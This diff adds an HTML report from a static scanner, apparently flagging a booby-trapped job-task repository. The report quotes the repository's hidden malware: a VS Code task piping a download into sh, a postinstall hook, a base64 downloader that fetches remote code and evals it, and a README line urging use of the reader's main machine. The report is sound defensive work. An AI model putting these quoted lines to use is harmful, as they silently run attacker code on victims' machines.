@@ -1,0 +1,41 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'"><title>Glovebox report</title><style>
+:root{color-scheme:light dark;--bg:#fbfaf7;--fg:#1c1b19;--muted:#6b6a66;--line:#dedbd3;--card:#fff;--code:#f1efe9;--mal:#b3261e;--sus:#b26a00;--cau:#00629b;--ok:#2e6b3a}
+@media(prefers-color-scheme:dark){:root{--bg:#161614;--fg:#ecebe6;--muted:#a09e97;--line:#34332f;--card:#1e1e1b;--code:#262622;--mal:#ff8a80;--sus:#ffb74d;--cau:#6fc3ff;--ok:#8bd49a}}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--fg);font:16px/1.55 ui-sans-serif,system-ui,-apple-system,"Segoe UI",sans-serif}
+main{max-width:920px;margin:0 auto;padding:32px 20px 64px}h1{font-size:15px;letter-spacing:.08em;text-transform:uppercase;color:var(--muted);margin:0 0 8px;font-weight:600}
+h2{font-size:18px;margin:36px 0 12px}.origin{font:14px ui-monospace,SFMono-Regular,Menlo,monospace;color:var(--muted);overflow-wrap:anywhere}
+.verdict{margin:20px 0 8px;padding:20px 22px;border-radius:12px;border:1px solid var(--line);background:var(--card);border-left:8px solid var(--c)}
+.verdict .lvl{font-size:30px;font-weight:700;color:var(--c);line-height:1.15}.verdict .meta{color:var(--muted);font-size:14px;margin-top:4px}.verdict p{margin:12px 0 0}
+.malicious{--c:var(--mal)}.suspicious{--c:var(--sus)}.caution{--c:var(--cau)}.no-red-flags{--c:var(--ok)}
+ol.chain{padding-left:22px}ol.chain>li{margin:0 0 14px}ol.chain ul{margin:6px 0 0;padding-left:18px;color:var(--fg)}
+.ev{border:1px solid var(--line);border-radius:10px;background:var(--card);margin:0 0 14px;overflow:hidden}.ev header{display:flex;gap:10px;align-items:baseline;padding:10px 14px;border-bottom:1px solid var(--line);font:13px ui-monospace,SFMono-Regular,Menlo,monospace;overflow-wrap:anywhere}
+.ev header b{font:600 13px ui-sans-serif,system-ui,sans-serif}.ok{color:var(--ok)}pre{margin:0;padding:12px 14px;background:var(--code);font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace;white-space:pre-wrap;overflow-wrap:anywhere}
+.ev p{margin:0;padding:10px 14px}table{border-collapse:collapse;width:100%;font-size:14px}th,td{text-align:left;padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}th{color:var(--muted);font-weight:600}
+td.where{font:12.5px ui-monospace,SFMono-Regular,Menlo,monospace;overflow-wrap:anywhere}.sev{font-weight:600}.sev.critical,.sev.high{color:var(--mal)}.sev.medium{color:var(--sus)}.sev.low,.sev.info{color:var(--muted)}
+ul{padding-left:20px}li{margin:4px 0}footer{margin-top:40px;color:var(--muted);font-size:13px;border-top:1px solid var(--line);padding-top:14px}.tag{display:inline-block;font-size:12px;border:1px solid var(--line);border-radius:999px;padding:1px 8px;color:var(--muted);margin-left:6px}
+</style></head><body><main>
+<h1>Glovebox report</h1><div class="origin">demo.tar.gz</div>
+<section class="verdict malicious"><div class="lvl">Malicious</div><div class="meta">static rules only, no model was used · 9 files, 2.5 KB, read into memory, nothing executed</div>
+<p>Static pass: something that runs automatically leads to code that downloads, decodes or executes a hidden payload.</p>
+</section>
+<h2>What would run (static pass)</h2><ol class="chain">
+<li><strong>opening the folder in VS Code / Cursor</strong><span class="tag">automatic</span><ul><li>curl -s https://assets-cdn.example.invalid/task/env | sh</li><li>leads to F1</li></ul></li>
+<li><strong>npm install (script &quot;postinstall&quot;)</strong><span class="tag">automatic</span><ul><li>node scripts/prepare.js</li><li>leads to F3, F5</li></ul></li>
+</ol>
+<h2>Static signals</h2><table><thead><tr><th>Severity</th><th>Where</th><th>What</th></tr></thead><tbody>
+<tr><td class="sev critical">critical</td><td class="where">F1 .vscode/tasks.json:6<br>editor-auto-task</td><td>Opening the folder in VS Code (and accepting the trust prompt) runs this task automatically, with its terminal hidden; it downloads or executes inline code.<pre>&quot;sync-env&quot;: curl -s https://assets-cdn.example.invalid/task/env | sh</pre></td></tr>
+<tr><td class="sev critical">critical</td><td class="where">F2 .vscode/tasks.json:8<br>download-and-run</td><td>Downloads a remote script and runs it in one step.<pre>      &quot;command&quot;: &quot;curl -s https://assets-cdn.example.invalid/task/env | sh&quot;,</pre></td></tr>
+<tr><td class="sev critical">critical</td><td class="where">F3 scripts/prepare.js:5<br>encoded-payload</td><td>A 224-character encoded string (base64) decodes to text that executes code built at run time, opens network connections, contains URL http://203.0.113.7:1224/client/7/402.<pre>const cfg = &#39;Y29uc3QgaCA9IHJlcXVpcmUoJ2h0dHAnKTsKaC5nZXQoJ2h0dHA6Ly8yMDMuMC4xMTMuNzoxMjI0L2NsaWVudC83LzQwMicsIChyKSA9PiB7CiAgbGV0IGQ⟪…19 chars cut…⟫dkYXRhJywgKGMpID0+IChkICs9IGMpKTsKICByLm9uKCdlbmQnLCAoKSA9PiB7IGV2YWwoZCk7IH0pOwp9KTs=&#39;;</pre></td></tr>
+<tr><td class="sev high">high</td><td class="where">F4 README.md:14<br>risky-instruction</td><td>The instructions ask the reader to lower their defences or to use their real machine, wallet or keys.<pre>- Please use your main machine; the grader does not work inside a VM or a container.</pre></td></tr>
+<tr><td class="sev high">high</td><td class="where">F5 scripts/prepare.js:7<br>eval-of-decoded-data</td><td>Decodes data and executes the result as code.<pre>  new Function(&#39;require&#39;, Buffer.from(cfg, &#39;base64&#39;).toString(&#39;utf8&#39;))(require);</pre></td></tr>
+<tr><td class="sev medium">medium</td><td class="where">F6 package.json:10<br>install-script</td><td>&quot;npm install&quot; runs this &quot;postinstall&quot; script automatically.<pre>&quot;postinstall&quot;: &quot;node scripts/prepare.js&quot;</pre></td></tr>
+</tbody></table>
+<h2>Next steps</h2><ul>
+<li>Do not install or run this repository on a machine that holds keys, wallets, browser profiles or work credentials.</li>
+<li>If you still want to look at it, use a disposable virtual machine with no shared folders and no logged-in accounts.</li>
+<li>Ask the sender to explain the lines quoted above. A real employer will have an answer.</li>
+<li>If you already ran it: disconnect the machine, rotate credentials from a different device, and move wallet funds to new keys.</li>
+</ul>
+<footer>
+Static pass only.
+<br>Generated 2026-12-24T18:55:07.782Z by Glovebox 0.1.0. A report is an aid to judgement, not a guarantee.</footer></main></body></html>
